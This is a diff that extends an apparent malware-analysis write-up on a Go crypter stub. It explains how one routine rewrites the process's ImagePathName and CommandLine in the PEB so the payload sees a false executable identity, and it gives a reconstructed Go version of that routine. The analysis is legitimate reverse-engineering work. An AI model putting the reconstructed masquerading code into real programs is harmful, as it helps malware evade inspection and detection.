@@ -179,3 +179,175 @@ That function uses the collected path to modify the process's image path and com
 A rather useful little trick when you're trying to make one program pretend to be another.
 
 We'll get to `wRl0JA5Toy4` later. For now, remember this path — it's going to play an important role in the next stages of the loader's execution.
+
+### `main.wRl0JA5Toy4` — Claypot (`main.claypot`)
+
+Remember the path we retrieved earlier with `self_pleasure`? Well, it's time to put it to some use.
+
+I've named this function `claypot`, as it prepares the environment for planting the payload. Its job is to take the path returned by `main.self_pleasure` and write it into two fields of the current process's parameters: `ImagePathName` and `CommandLine`.
+
+Both fields reside in the `RTL_USER_PROCESS_PARAMETERS` structure, which is referenced by the Process Environment Block (PEB).
+
+After this function finishes its job, code reading these fields will see the crypter stub's path as the executable's identity, with the command line containing no additional arguments. This is particularly useful when the payload is executed in the context of the prepared process and expects to find its original executable identity.
+
+Let's break down how this little piece of magic works.
+
+**1. Finding the process parameters**
+
+First, the function calls another obfuscated routine, `vILjTmjDw7Ldlp`, which retrieves the current thread's TEB using `NtQueryInformationThread`.
+
+From there, it follows two pointers:
+
+- `TEB + 0x60` → PEB.
+- `PEB + 0x20` → `ProcessParameters`.
+
+If the resulting pointer is NULL, the function executes a junk block and returns without making any changes.
+
+**2. Preparing the new command line**
+
+Next, it constructs a new string using `runtime.concatstring3`.
+
+The original executable path is concatenated with a double quote on each side, resulting in something like:
+
+```text
+"C:\...\stub.exe"
+```
+
+This is then converted into UTF-16 using `syscall.UTF16FromString`, which also appends the terminating NULL character.
+
+**3. Allocating memory**
+
+Now the function needs somewhere to put its freshly prepared string.
+
+It calls the `whIDkj` wrapper, which resolves to `VirtualAlloc`, requesting a new memory region with:
+
+- `MEM_COMMIT | MEM_RESERVE` (`0x3000`)
+- `PAGE_READWRITE` (`0x04`)
+
+The allocation size is calculated from the UTF-16 string length. If the allocation fails, another junk block is executed and the function returns.
+
+Otherwise, a short loop copies the UTF-16 characters into the newly allocated buffer, one character at a time.
+
+**4. Rewriting the process parameters**
+
+Finally, we reach the interesting part.
+
+The function modifies two `UNICODE_STRING` structures inside `RTL_USER_PROCESS_PARAMETERS`:
+
+| Field | Offset (x64) | Modification |
+|---|---:|---|
+| `ImagePathName` | `+0x60` | Buffer points to the new allocation |
+| `CommandLine` | `+0x70` | Buffer points to the same allocation |
+
+For both structures, it updates:
+
+- `Buffer` — pointer to the newly allocated UTF-16 string.
+- `Length` — string length in bytes, excluding the terminating NULL.
+- `MaximumLength` — allocated string length in bytes, including the terminating NULL.
+
+Notice that both fields point to exactly the same memory allocation. The function doesn't create two separate strings; it simply makes both structures reference the same buffer.
+
+And that's it. No sophisticated encryption, no complicated API gymnastics. Just a little manipulation of the process parameters to make the loader's identity look like the executable it wants the payload to believe it is.
+
+### Reconstructed Go code
+
+Below is my reconstruction of the function, staying as close as possible to the original implementation and observed behaviour:
+
+```go
+package main
+
+import (
+    "syscall"
+    "unsafe"
+)
+
+// UNICODE_STRING on x64:
+// Length and MaximumLength are measured in bytes.
+// Followed by 4 bytes of padding and a buffer pointer.
+type unicodeString struct {
+    Length        uint16
+    MaximumLength uint16
+    _             uint32
+    Buffer        uintptr
+}
+
+// wRl0JA5Toy4 makes the process's image path and command line
+// point to the stub's own path.
+func wRl0JA5Toy4(selfPath string) {
+
+    teb := vILjTmjDw7Ldlp(0, 0, 0, 0)
+
+    peb := *(*uintptr)(
+        unsafe.Pointer(teb + 0x60),
+    )
+
+    params := *(*uintptr)(
+        unsafe.Pointer(peb + 0x20),
+    )
+
+    if params == 0 {
+        return
+    }
+
+    cmd := `"` + selfPath + `"`
+
+    w, _ := syscall.UTF16FromString(cmd)
+
+    n := len(w)
+
+    mem, _ := whIDkj(
+        0,
+        uintptr(2*n+2),
+        0x3000,
+        0x04,
+        0,
+        0,
+    )
+
+    if mem == 0 {
+        return
+    }
+
+    dst := (*[1 << 20]uint16)(
+        unsafe.Pointer(mem),
+    )
+
+    for i := 0; i < n; i++ {
+        dst[i] = w[i]
+    }
+
+    img := (*unicodeString)(
+        unsafe.Pointer(params + 0x60),
+    )
+
+    img.Buffer = mem
+    img.Length = uint16((n - 1) * 2)
+    img.MaximumLength = uint16(n * 2)
+
+    cl := (*unicodeString)(
+        unsafe.Pointer(params + 0x70),
+    )
+
+    cl.Buffer = mem
+    cl.Length = uint16((n - 1) * 2)
+    cl.MaximumLength = uint16(n * 2)
+}
+```
+
+The helper routines used by this function:
+
+```go
+func vILjTmjDw7Ldlp(
+    a, b, c, d uintptr,
+) uintptr
+
+func whIDkj(
+    addr, size uintptr,
+    allocType, protect uint32,
+    x int,
+    y float64,
+) (uintptr, error)
+```
+
+
+
